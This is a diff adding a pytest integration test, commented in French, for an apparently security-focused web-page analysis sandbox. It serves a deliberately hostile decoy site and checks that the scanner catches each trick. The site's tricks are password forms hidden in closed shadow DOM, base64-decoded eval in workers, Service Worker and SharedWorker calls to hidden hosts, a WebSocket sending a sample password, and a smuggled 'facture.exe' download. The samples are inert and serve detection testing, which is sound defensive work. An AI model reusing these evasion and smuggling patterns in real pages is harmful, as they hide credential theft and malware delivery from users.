@@ -1,0 +1,200 @@
+# SPDX-FileCopyrightText: 2026 GuatX
+# SPDX-License-Identifier: AGPL-3.0-or-later
+"""Les angles morts, contre les images réelles : Web Workers, WebSocket, shadow DOM
+fermés, SharedWorker et Service Worker (hôtes seulement), et la session interactive.
+
+Le garde de sortie est ACTIF : c'est son relais qui voit les hôtes. Un `sitecustomize`
+monté dans le conteneur fait résoudre tout nom vers le site piège, dont l'adresse est
+privée. La page est ouverte sur `localhost`, seule origine en clair où un Service Worker
+s'installe ; le navigateur envoie cette adresse au garde comme les autres."""
+from __future__ import annotations
+
+import json
+import shutil
+import subprocess
+import time
+import uuid
+from concurrent.futures import ThreadPoolExecutor
+from pathlib import Path
+
+import pytest
+
+pytestmark = pytest.mark.integration
+
+_ROOT = Path(__file__).resolve().parent.parent
+_BATCH, _SESSION = "ocular-runner-recon:latest", "ocular-runner-recon-vnc:latest"
+_SECRET = "essai"
+
+_SITE = r'''
+import base64, hashlib, http.server
+# Coupé en deux : entier, il serait lu dans le script lui-même et ne prouverait rien.
+FORM = "'<fo' + `rm action='http://%s.test/p' method='post'><input type='password'></form>`"
+PAGES = {
+    "/piege": """<!doctype html><title>Piege</title><div id="h"></div><iframe src="/cadre"></iframe><script>
+document.getElementById("h").attachShadow({mode: "closed"}).innerHTML = """ + FORM % "ombre-fermee" + """;
+new Worker("/w.js");
+new Worker(URL.createObjectURL(new Blob(["eval(atob('MQ=='));fetch('http://localhost:9000/depuis-blob')"])));
+new SharedWorker("/partage.js");
+navigator.serviceWorker.register("/service.js");
+const s = new WebSocket("ws://localhost:9000/ws"); s.onopen = () => s.send("mot-de-passe=abc");
+</script>""",
+    "/cadre": """<!doctype html><div id="c"></div><script>
+document.getElementById("c").attachShadow({mode: "closed"}).innerHTML = """ + FORM % "ombre-du-cadre" + """;
+</script>""",
+    "/w.js": "importScripts('/lib.js'); setTimeout(() => fetch('/tardif-worker', {method: 'POST', body: 'x'}), 2500)",
+    "/lib.js": "eval(atob('Mg=='))",
+    "/partage.js": "fetch('http://partage.test:9000/x', {mode: 'no-cors'})",
+    "/service.js": "oninstall = e => e.waitUntil(fetch('http://service.test:9000/x', {mode: 'no-cors'}))",
+    "/remise": """<!doctype html><title>Remise</title><script>setTimeout(() => {
+const a = document.createElement("a"); a.download = "facture.exe";
+a.href = URL.createObjectURL(new Blob([new Uint8Array([77, 90, 1])])); document.body.append(a); a.click(); }, 500)
+</script>""",
+}
+
+class H(http.server.BaseHTTPRequestHandler):
+    protocol_version = "HTTP/1.1"
+    def do_GET(self):
+        path = self.path.split("?")[0]
+        if path == "/ws":
+            key = self.headers["Sec-WebSocket-Key"] + "258EAFA5-E914-47DA-95CA-C5AB0DC85B11"
+            self.send_response(101)
+            self.send_header("Upgrade", "websocket")
+            self.send_header("Connection", "Upgrade")
+            self.send_header("Sec-WebSocket-Accept", base64.b64encode(hashlib.sha1(key.encode()).digest()).decode())
+            self.end_headers()
+            self.connection.settimeout(20)
+            try:
+                while self.connection.recv(1000): pass
+            except OSError: pass
+            self.close_connection = True
+            return
+        body = PAGES.get(path, "ok").encode()
+        self.send_response(200)
+        self.send_header("Content-Type", "text/javascript" if path.endswith(".js") else "text/html; charset=utf-8")
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+    def do_POST(self):
+        self.rfile.read(int(self.headers.get("Content-Length") or 0))
+        self.do_GET()
+    def log_message(self, *a):
+        pass
+
+http.server.ThreadingHTTPServer(("0.0.0.0", 9000), H).serve_forever()
+'''
+
+_ASK = """import json, sys, urllib.request
+method, path, body = sys.argv[1:]
+req = urllib.request.Request("http://127.0.0.1:8090" + path, method=method, data=body.encode() or None,
+                             headers={"X-Session-Secret": "%s", "Content-Type": "application/json"})
+print(urllib.request.urlopen(req, timeout=60).read().decode())""" % _SECRET
+
+
+def _run(*args: str, **kw) -> subprocess.CompletedProcess:
+    return subprocess.run(["docker", *args], cwd=_ROOT, capture_output=True, **kw)
+
+
+@pytest.fixture(scope="module")
+def results(tmp_path_factory) -> dict[str, dict]:
+    if shutil.which("docker") is None:
+        pytest.skip("docker CLI absent de l'hôte")
+    if _run("image", "inspect", _BATCH, _SESSION).returncode != 0:
+        pytest.skip("images runner absentes (make build-runner)")
+    from sandbox.containers import RECON_SECCOMP, base_hardening
+    suffix = uuid.uuid4().hex[:8]
+    net, site, session = (f"ocular-aveugle-{kind}-{suffix}" for kind in ("net", "site", "session"))
+    patch = tmp_path_factory.mktemp("patch") / "sitecustomize.py"
+    patch.write_text("import socket\nimport engine.ssrf\n"
+                     f"engine.ssrf.resolve_allowed_ip = lambda host, port=0: socket.gethostbyname('{site}')\n")
+    patch.chmod(0o644)
+
+    def container(name: str) -> list[str]:
+        return [*base_hardening(name), "--network", net, "--security-opt", f"seccomp={RECON_SECCOMP}",
+                "--tmpfs", "/work:size=512m,mode=1777", "--tmpfs", "/tmp:size=64m,mode=1777",
+                "--memory", "3g", "--pids-limit", "512",
+                "-v", f"{patch}:/patch/sitecustomize.py:ro", "-e", "PYTHONPATH=/patch:/app"]
+
+    def capture() -> dict:
+        proc = _run("run", *container(f"ocular-aveugle-{uuid.uuid4().hex[:8]}"), _BATCH,
+                    "--url", "http://localhost:9000/piege", timeout=120)
+        assert proc.stdout, proc.stderr.decode()[-2000:]
+        return json.loads(proc.stdout)["result"]
+
+    def ask(method: str, path: str, body: str = "") -> dict:
+        proc = _run("exec", session, "python", "-c", _ASK, method, path, body, timeout=90)
+        assert proc.returncode == 0, proc.stderr.decode()[-1500:]
+        return json.loads(proc.stdout)
+
+    def interactive() -> dict[str, dict]:
+        started = _run("run", "-d", *container(session), "-e", f"OCULAR_SESSION_SECRET={_SECRET}", _SESSION)
+        assert started.returncode == 0, started.stderr.decode()
+        for _ in range(60):
+            if _run("exec", session, "python", "-c", _ASK, "GET", "/health", "").returncode == 0:
+                break
+            time.sleep(1)
+        out = {}
+        for page in ("remise", "piege"):
+            ask("POST", "/goto", json.dumps({"url": f"http://localhost:9000/{page}"}))
+            time.sleep(5)
+            out[f"live-{page}"] = ask("GET", "/live")
+        out["session"] = ask("POST", "/capture", "{}")["result"]
+        return out
+
+    _run("network", "create", net, check=True)
+    try:
+        _run("run", "-d", "--rm", "--name", site, "--network", net, "python:3.11-slim",
+             "python3", "-c", _SITE, check=True)
+        time.sleep(2)
+        with ThreadPoolExecutor(max_workers=2) as pool:
+            batch, live = pool.submit(capture), pool.submit(interactive)
+            yield {"batch": batch.result(), **live.result()}
+    finally:
+        _run("rm", "-f", site, session)
+        _run("network", "rm", net)
+
+
+@pytest.mark.parametrize("tier", ["batch", "session"])
+def test_what_workers_ask_for_is_listed(results, tier):
+    asked = {n["url"].split(":9000", 1)[-1]: n for n in results[tier]["network"] if n["resource_type"] == "worker"}
+    assert {"/lib.js", "/tardif-worker", "/depuis-blob"} <= set(asked)
+    assert asked["/tardif-worker"]["initiator"].endswith("/w.js")
+    assert asked["/depuis-blob"]["initiator"].startswith("blob:")
+
+
+@pytest.mark.parametrize("tier", ["batch", "session"])
+def test_worker_code_is_read(results, tier):
+    scripts = {s["url"].split(":9000", 1)[-1]: s for s in results[tier]["scripts"]}
+    assert scripts["/w.js"]["sha256"] and "Base64 decode" in scripts["/lib.js"]["rules"]
+    (blob,) = [s for s in results[tier]["scripts"] if s["url"].startswith("blob:")]
+    assert blob["sha256"] and "Dynamic code evaluation" in blob["rules"]
+
+
+@pytest.mark.parametrize("tier", ["batch", "session"])
+def test_websocket_messages_are_kept(results, tier):
+    sent = [n for n in results[tier]["network"] if n["method"] == "SEND"]
+    assert [n["post_data"] for n in sent] == ["mot-de-passe=abc"]
+
+
+@pytest.mark.parametrize("tier", ["batch", "session"])
+def test_closed_shadow_roots_are_read(results, tier):
+    forms = {f["action"]: f["source"] for f in results[tier]["dom"]["forms"]}
+    assert forms["http://ombre-fermee.test/p"] == "shadow-dom"
+    assert forms["http://ombre-du-cadre.test/p"].endswith("/cadre")
+
+
+@pytest.mark.parametrize("tier", ["batch", "session"])
+def test_hosts_reached_behind_the_browser_s_back_are_named(results, tier):
+    assert {"partage.test", "service.test"} <= set(results[tier]["unseen_hosts"])
+    assert "localhost" not in results[tier]["unseen_hosts"]
+
+
+def test_a_file_handed_over_in_a_session_is_identified(results):
+    for tier in ("live-remise", "session"):
+        (d,) = results[tier]["downloads"]
+        assert (d["filename"], d["kind"], d["size"], d["trigger"]) == ("facture.exe", "pe", 3, "session")
+        assert d["sha256"] and d["smuggled"]
+    assert results["live-remise"]["verdict"] == "suspicious"
+
+
+def test_the_live_panel_shows_the_closed_form(results):
+    assert "http://ombre-fermee.test/p" in [f["action"] for f in results["live-piege"]["forms"]]
